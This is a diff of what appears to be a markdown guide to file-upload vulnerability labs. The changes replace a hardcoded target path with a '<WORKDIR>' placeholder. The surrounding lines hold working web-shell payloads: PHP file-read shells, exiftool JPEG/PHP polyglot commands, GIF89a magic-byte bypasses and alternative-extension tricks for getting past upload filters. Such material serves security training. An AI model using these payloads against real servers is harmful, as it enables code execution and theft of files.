@@ -48,7 +48,7 @@ GET /files/avatars/exploit.php?command=id HTTP/1.1
 To read a specific file:
 
 ```php
-<?php echo file_get_contents('/home/carlos/secret'); ?>
+<?php echo file_get_contents('<WORKDIR>/secret'); ?>
 ```
 
 ### 2. Bypass Content-Type validation
@@ -173,7 +173,7 @@ Validation sees `.jpg`; the filesystem writes `exploit.php`.
 When the server validates actual image dimensions or magic bytes (e.g., JPEG starts with `FF D8 FF`), create a polyglot file that is a valid JPEG but contains PHP code in metadata:
 
 ```bash
-exiftool -Comment="<?php echo 'START ' . file_get_contents('/home/carlos/secret') . ' END'; ?>" cat.jpg -o polyglot.php
+exiftool -Comment="<?php echo 'START ' . file_get_contents('<WORKDIR>/secret') . ' END'; ?>" cat.jpg -o polyglot.php
 ```
 
 Upload `polyglot.php`. It passes image validation but executes as PHP because the extension takes precedence.
@@ -313,7 +313,7 @@ Prepend the ASCII GIF89a magic string directly in the file body before the PHP p
 
 ```
 GIF89a
-<?php echo file_get_contents('/home/carlos/secret'); ?>
+<?php echo file_get_contents('<WORKDIR>/secret'); ?>
 ```
 
 Upload with a `.php` extension. The server reads `GIF89a` and considers it a GIF; PHP ignores the leading garbage and executes from the `<?php` tag onward.
@@ -498,7 +498,7 @@ No upload protection at all. Upload a minimal PHP shell directly.
 3. Change `filename="avatar.png"` to `filename="exploit.php"`, replace image bytes with:
 
 ```php
-<?php echo file_get_contents('/home/carlos/secret'); ?>
+<?php echo file_get_contents('<WORKDIR>/secret'); ?>
 ```
 
 4. Send — server confirms upload to `/files/avatars/`.
@@ -550,7 +550,7 @@ Alternative PHP-executable extensions to try when `.php` is denied:
 
 1. Upload `phpinfo.php` → blocked.
 2. Try `phpinfo.jpg.php` → also blocked (server checks full filename).
-3. Rename to `exploit.phtml` with payload `<?php echo file_get_contents('/home/carlos/secret'); ?>`.
+3. Rename to `exploit.phtml` with payload `<?php echo file_get_contents('<WORKDIR>/secret'); ?>`.
 4. Upload succeeds. Access `/files/avatars/exploit.phtml` → executes as PHP.
 
 ---
@@ -581,7 +581,7 @@ Server validates magic bytes. Two bypass approaches:
 
 ```
 GIF89a
-<?php echo file_get_contents('/home/carlos/secret'); ?>
+<?php echo file_get_contents('<WORKDIR>/secret'); ?>
 ```
 
 Set `filename="exploit.php"` and `Content-Type: image/gif`. Server reads `GIF89a` header and accepts; PHP executes from `<?php` onward.
@@ -589,7 +589,7 @@ Set `filename="exploit.php"` and `Content-Type: image/gif`. Server reads `GIF89a
 **Option B — ExifTool JPEG polyglot:**
 
 ```bash
-exiftool -Comment="<?php echo 'START ' . file_get_contents('/home/carlos/secret') . ' END'; ?>" input.png -o polyglot.php
+exiftool -Comment="<?php echo 'START ' . file_get_contents('<WORKDIR>/secret') . ' END'; ?>" input.png -o polyglot.php
 ```
 
 Upload `polyglot.php`. Valid JPEG/PNG structure passes content inspection; PHP executes the Comment field as code.
@@ -620,7 +620,7 @@ Exploit steps:
 1. Create `shell.php`:
 
 ```php
-<?php echo file_get_contents('/home/carlos/secret'); ?>
+<?php echo file_get_contents('<WORKDIR>/secret'); ?>
 ```
 
 2. Capture the `POST /my-account/avatar` upload in Burp; send to Intruder.
